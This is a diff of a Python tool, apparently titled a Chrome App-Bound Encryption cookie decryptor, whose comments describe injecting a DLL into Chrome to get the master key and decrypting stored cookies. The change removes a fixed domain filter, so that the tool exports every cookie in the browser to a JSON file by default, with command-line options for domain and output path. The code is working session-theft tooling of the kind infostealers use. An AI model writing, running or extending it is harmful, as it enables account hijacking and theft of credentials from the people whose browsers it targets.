@@ -101,6 +101,7 @@ all_in_one.py — Chrome ABE (App-Bound Encryption) Cookie 解密器 完整单�
 # ──────────────────────────────────────────────────────────────────────────────
 # 标准库导入
 # ──────────────────────────────────────────────────────────────────────────────
+import argparse        # 命令行参数解析
 import base64          # 用于 base64 解码 Local State 中的加密密钥
 import ctypes          # 核心：调用 Windows API 和内存操作
 import ctypes.wintypes as wt  # Windows 常用类型：HANDLE, DWORD, BOOL 等
@@ -145,11 +146,8 @@ USER_DATA     = os.path.expandvars(r"%LOCALAPPDATA%\Google\Chrome\User Data")
 # 该字段是 Base64 编码的 DPAPI+IElevator2 双重加密的 AES 主密钥
 LOCAL_STATE   = os.path.join(USER_DATA, "Local State")
 
-# 只提取包含此关键词的域名下的 cookie（可改为空字符串提取全部）
-DOMAIN_FILTER = "threatbook"
-
-# 解密结果的 JSON 输出路径
-OUT_JSON      = os.path.join(tempfile.gettempdir(), "threatbook_cookies.json")
+# 解密结果的 JSON 输出路径（默认导出全部 cookie）
+OUT_JSON      = os.path.join(tempfile.gettempdir(), "chrome_cookies.json")
 
 
 # ══════════════════════════════════════════════════════════════════════════════
@@ -885,6 +883,29 @@ def main():
     完整的注入流程入口：
         初始化 → 定位Chrome → 读取加密密钥 → 注入DLL → 等待管道数据 → 解密Cookie
     """
+    # ══════════════════════════════════════════════════════════════════════════
+    # 解析命令行参数
+    # ══════════════════════════════════════════════════════════════════════════
+    parser = argparse.ArgumentParser(
+        description="Chrome ABE Cookie 解密器",
+        formatter_class=argparse.RawDescriptionHelpFormatter,
+    )
+    parser.add_argument(
+        "-d", "--domain",
+        default=None,
+        metavar="DOMAIN",
+        help="域名过滤关键词（例如 threatbook）；不指定则导出全部 cookie",
+    )
+    parser.add_argument(
+        "-o", "--output",
+        default=OUT_JSON,
+        metavar="PATH",
+        help=f"输出 JSON 路径（默认: {OUT_JSON}）",
+    )
+    args = parser.parse_args()
+    domain_filter = args.domain   # None 表示不过滤
+    out_path      = args.output
+
     print("[*] Pure Python Chrome ABE 注入器 启动")
 
     # ══════════════════════════════════════════════════════════════════════════
@@ -1383,16 +1404,26 @@ def main():
     # 以只读模式打开（uri=True 允许使用 file:path?mode=ro 格式）
     con = sqlite3.connect(f"file:{cookies_db_path}?mode=ro", uri=True)
 
-    # 查询指定域名下的所有 cookie（LIKE 模糊匹配）
-    rows = con.execute(
-        "SELECT host_key, name, path, encrypted_value, "
-        "       expires_utc, is_secure, is_httponly, samesite "
-        "FROM cookies "
-        "WHERE host_key LIKE ?",
-        (f"%{DOMAIN_FILTER}%",)   # 例："%threatbook%"
-    ).fetchall()
+    # 查询指定域名下的所有 cookie（LIKE 模糊匹配；不指定 domain_filter 则导出全部）
+    if domain_filter:
+        rows = con.execute(
+            "SELECT host_key, name, path, encrypted_value, "
+            "       expires_utc, is_secure, is_httponly, samesite "
+            "FROM cookies "
+            "WHERE host_key LIKE ?",
+            (f"%{domain_filter}%",)
+        ).fetchall()
+    else:
+        rows = con.execute(
+            "SELECT host_key, name, path, encrypted_value, "
+            "       expires_utc, is_secure, is_httponly, samesite "
+            "FROM cookies"
+        ).fetchall()
     con.close()
-    print(f"[+] 匹配域名 '{DOMAIN_FILTER}' 的 Cookie 行数: {len(rows)}")
+    if domain_filter:
+        print(f"[+] 匹配域名 '{domain_filter}' 的 Cookie 行数: {len(rows)}")
+    else:
+        print(f"[+] 导出全部 Cookie 行数: {len(rows)}")
 
     # ── Chrome 时间戳说明 ─────────────────────────────────────────────────────
     # Chrome 使用 Windows FILETIME 格式的微秒数，
@@ -1459,9 +1490,9 @@ def main():
     # ══════════════════════════════════════════════════════════════════════════
     # 步骤 12：输出结果
     # ══════════════════════════════════════════════════════════════════════════
-    with open(OUT_JSON, "w", encoding="utf-8") as f:
+    with open(out_path, "w", encoding="utf-8") as f:
         json.dump(results, f, ensure_ascii=False, indent=2)
-    print(f"\n[+] 成功解密 {len(results)} 条 Cookie → {OUT_JSON}")
+    print(f"\n[+] 成功解密 {len(results)} 条 Cookie → {out_path}")
 
 
 # ══════════════════════════════════════════════════════════════════════════════
